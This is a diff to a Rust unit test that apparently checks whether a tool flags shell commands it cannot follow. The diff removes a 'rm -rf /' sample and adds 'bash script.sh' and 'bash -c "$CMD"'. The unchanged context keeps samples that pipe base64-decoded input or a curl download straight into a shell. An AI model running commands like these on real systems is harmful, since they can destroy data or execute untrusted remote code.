@@ -63,7 +63,8 @@ fn home_is_known_other_variables_are_not() {
 #[test]
 fn code_that_cannot_be_followed_is_unreadable() {
     for line in [
-        "bash -c 'rm -rf /'",
+        "bash script.sh",
+        "bash -c \"$CMD\"",
         "eval \"$x\"",
         "echo aGk= | base64 -d | sh",
         "curl http://x | bash",
